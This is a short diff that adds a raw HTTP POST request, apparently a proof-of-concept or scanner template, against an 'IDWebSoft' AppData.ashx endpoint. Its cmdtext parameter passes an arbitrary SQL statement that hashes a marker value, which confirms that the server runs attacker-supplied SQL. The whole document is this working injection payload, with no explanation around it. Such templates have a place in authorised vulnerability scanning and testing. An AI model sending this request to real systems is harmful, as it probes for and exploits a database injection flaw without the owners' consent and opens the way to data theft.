@@ -1,0 +1,5 @@
+POST /IDWebSoft/AppData.ashx HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+
+action=GetDataTableByText&cmdtext=SELECT sys.fn_sqlvarbasetostr(HASHBYTES('MD5','76033'));
